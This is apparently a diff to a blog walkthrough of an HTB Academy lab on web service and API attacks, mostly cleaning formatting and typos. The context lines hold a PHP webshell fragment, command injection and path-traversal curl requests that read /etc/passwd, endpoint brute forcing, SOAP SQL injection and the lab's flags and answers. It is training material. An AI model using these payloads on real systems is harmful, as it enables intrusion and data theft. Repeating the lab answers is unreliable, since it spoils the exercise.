@@ -64,7 +64,7 @@ where they reside and the method-calling convention.'
 GPT explanation:
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p001_01.png)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### SOAPAction Spoofing
@@ -98,10 +98,10 @@ saved in the pwnbox as `script.py`. The marked part is the command being run –
 We can see the architecture in the 'result' tag.
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 
 ### Information Disclosure (with a twist of SQLi)
@@ -119,27 +119,35 @@ curl http://<target-IP>:3003/ping-server.php/system/ls
 ```
 
 
-Question: To execute commands featuring arguments via http://<TARGET
-IP>:3003/ping-server.php/system/{cmd} you may have to use ______. Answer
-options (without quotation marks): "Encryption", "Hashing", "URL Encoding"
-Answer: URL Encoding
-Method: as the command injection is done on a web service, URL encoding
+> **Lab Question**: To execute commands featuring arguments via http://<TARGET IP>:3003/ping-server.php/system/{cmd} you may have to use ______. Answer options (without quotation marks): "Encryption", "Hashing", "URL Encoding"
+>
+> **Flag / Answer**: `URL Encoding`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+As the command injection is done on a web service, URL encoding
 might be necessary.
 
 API Attacks
 Information Disclosure (with a twist of SQLi):
-Question: What is the username of the third user (id=3)?
-Answer: WebServices
-Method: we run the command:
+> **Lab Question**: What is the username of the third user (id=3)?
+>
+> **Flag / Answer**: `WebServices`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We run the command:
 ```bash
 curl http://<target-IP>:3003/?id=3
 ```
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 > **Lab Question (Page 4)**: Identify the username of the user that has a position of 736373 through SQLi. Submit it as your answer.
@@ -160,10 +168,10 @@ dump the databases, '-v 0' is to suppress noise in the output)
 *
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p004_01.png)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 ### Arbitrary File Upload
@@ -184,15 +192,15 @@ We will upload the webshell
 ($_REQUEST['cmd']); system($cmd); die; }?>
 
 
-Using anyonmous upload.
+Using anonymous upload.
 
 Upon upload – we are directed to this page:
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 > **Lab Question (Page 6)**: Through the LFI vulnerability identify an existing user on the server whose name starts with "ub". Answer format: ub****
@@ -202,7 +210,7 @@ Upon upload – we are directed to this page:
 
 #### Technical Methodology & Exploit Execution:
 
-we now check port 3000 of the target mahcine:
+we now check port 3000 of the target machine:
 ```bash
 curl http://<target-IP>:3000/api
 ```
@@ -210,7 +218,7 @@ curl http://<target-IP>:3000/api
 
 It's up.
 
-Lets run API endpoint brute force using the wordlist 'common-api-endpoints-
+Let's run API endpoint brute force using the wordlist 'common-api-endpoints-
 mazen160.txt' – downloaded manually to the pwnbox, and the tool ffuf:
 ```bash
 ffuf -w "common-api-endpoints-mazen160.txt" -u
@@ -218,13 +226,13 @@ ffuf -w "common-api-endpoints-mazen160.txt" -u
 ```
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.3 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p006_03.jpg)
-*_Figure 6.3 — Lab execution and output verification (Page 6)_*
+*Figure 6.3 — Lab execution and output verification (Page 6)*
 
 
 There is the API endpoint /api/download.
@@ -239,18 +247,19 @@ We need a file name.
 
 We will use LFI to get the content of the users, from '/etc/passwd', and filtering
 for 'ub':
-curl
-`http://10.129.152.166:3000/api/download/..%2f..%2f..%2f..%2f`
-etc%2fpasswd | grep ub
+
+```bash
+curl http://10.129.152.166:3000/api/download/..%2f..%2f..%2f..%2f etc%2fpasswd | grep ub
+```
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 ### Cross-Site Scripting (XSS)
@@ -271,17 +280,21 @@ Now let's test it:
 No alert were prompted.
 
 Server-Side Request Forgery (SSRF):
-Question: Can you leverage the SSRF vulnerability to identify port 3002
-listening locally on the web server? Answer format: Yes, No
-Answer: Yes
-Method: SSRF allows the attacker to forge requests in behalf of the server,
+> **Lab Question**: Can you leverage the SSRF vulnerability to identify port 3002 listening locally on the web server? Answer format: Yes, No
+>
+> **Flag / Answer**: `Yes`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+SSRF allows the attacker to forge requests in behalf of the server,
 including a command to check localhost running services in the server .
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p008_01.png)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 ### Capstone: Skills Assessment
@@ -294,27 +307,32 @@ including a command to check localhost running services in the server .
 #### Technical Methodology & Exploit Execution:
 
 XML External Entity (XXE) Injection:
-Question: What URI scheme should you specify inside an entity to retrieve the
-content of an internal file? Answer options (without quotation marks): "http",
-"https", "data", "file"
-Answer: file
-Method: 'We have called our external entity somename, and it will use the SYSTEM
+> **Lab Question**: What URI scheme should you specify inside an entity to retrieve the content of an internal file? Answer options (without quotation marks): "http", "https", "data", "file"
+>
+> **Flag / Answer**: `file`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+'We have called our external entity somename, and it will use the SYSTEM
 keyword, which must have the value of a URL, or we can try using a URI scheme/protocol
 such as file:// to call internal files.'
 
 Web Service & API Attacks - Skills Assessment:
-Question: Submit the password of the user that has a username of "admin".
-Answer format: FLAG{string}. Please note that the service will respond
-successfully only after submitting the proper SQLi payload, otherwise it will
-hang or throw an error .
-Answer: FLAG{1337_SQL_INJECTION_IS_FUN_:)}
-Method: we will start by entering:
+> **Lab Question**: Submit the password of the user that has a username of "admin". Answer format: FLAG{string}. Please note that the service will respond successfully only after submitting the proper SQLi payload, otherwise it will hang or throw an error .
+>
+> **Flag / Answer**: `FLAG{1337_SQL_INJECTION_IS_FUN_:)}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will start by entering:
 `http://<target-IP>:3001`
 
 
 We get a login form.
 
-Lets intercept the login request with burpsuite:
+Let's intercept the login request with burpsuite:
 
 We can observe that the parameters are sent via XML.
 
@@ -325,10 +343,10 @@ we send SOAP (Simple Object Access Protocol) to the server WSDL page:
 `http://<target-IP>:3002/wsdl`
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p010_02.png)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 
 first – some explanation about the SOAP and WSDL:
@@ -346,13 +364,13 @@ The entire page will not be displayed due to length, but the relevant part is
 marked – the parameters: username and password.
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p011_01.png)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p011_03.jpg)
-*_Figure 11.3 — Lab execution and output verification (Page 11)_*
+*Figure 11.3 — Lab execution and output verification (Page 11)*
 
 
 Now – we will develop the SOAP request to the WSDL page, in the 'user'
@@ -395,13 +413,13 @@ We will save the script as 'SOAP .py':
 
 *in red – the SQL Injection payload. in cyan – the target server IP*.
 
-Lets run it:
+Let's run it:
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/web-service-and-api-attacks/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 ---
